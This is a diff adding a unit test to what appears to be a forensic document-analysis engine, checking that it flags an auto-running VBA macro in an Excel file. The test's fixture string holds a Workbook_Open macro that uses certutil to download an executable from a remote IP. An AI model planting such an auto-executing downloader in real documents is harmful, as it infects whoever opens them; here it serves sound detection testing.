@@ -5,6 +5,7 @@ import unittest
 from pathlib import Path
 
 sys.path[:0] = [str(Path(__file__).resolve().parent), str(Path(__file__).resolve().parents[1]), str(Path(__file__).resolve().parents[1] / "fixtures")]
+import cfbfix as CF  # noqa: E402
 import docfix as D  # noqa: E402
 import test_engine_investigate as _ti  # noqa: E402
 from argus_core.engine.report import verify_report  # noqa: E402
@@ -42,6 +43,17 @@ class Documents(_ti.Investigate):
         self.assertEqual(macro["severity"], "high")                                            # macro in a package that does not declare a macro-enabled type
         tl = [e for e in rep["timeline"] if e["kind"].startswith("doc.")]
         self.assertEqual(len(tl), 3)                                                           # docx created+modified, pdf created; EXIF time has no zone, so none
+
+    def test_ooxml_macro_source_is_read(self):
+        src = 'Attribute VB_Name = "Module1"\r\nSub Workbook_Open()\r\n  Shell "cmd /c certutil -urlcache -f http://198.51.100.7/x x.exe"\r\nEnd Sub\r\n'
+        xlsm = D.ooxml("xlsx", macro=CF.build(CF.vba_project([("Module1", src)], prefix="")), ct_extra='<Override ContentType="application/vnd.ms-excel.sheet.macroEnabled.main+xml"/>')
+        _, rep = self._go(xlsm)
+        self.assertEqual(sorted(f["rule"] for f in rep["findings"] if f["rule"]), ["ole_vba_autoexec", "ole_vba_suspicious_calls", "ooxml_macro_project"])
+        auto = next(f for f in rep["findings"] if f["rule"] == "ole_vba_autoexec")
+        self.assertEqual((auto["severity"], auto["basis"][0]["locator"]), ("high", "vbaProject.bin module Module1"))
+        macro = next(f for f in rep["findings"] if f["rule"] == "ooxml_macro_project")
+        self.assertEqual(macro["severity"], "medium")
+        self.assertIn("The macro source was read, never run.", macro["detail"])
 
     def test_a_clean_document_yields_no_findings_and_non_documents_skip_the_task(self):
         ts, rep = self._go(D.ooxml("xlsx", core={"dc:creator": "carol"}), b"plain text that is not any supported evidence type\n")
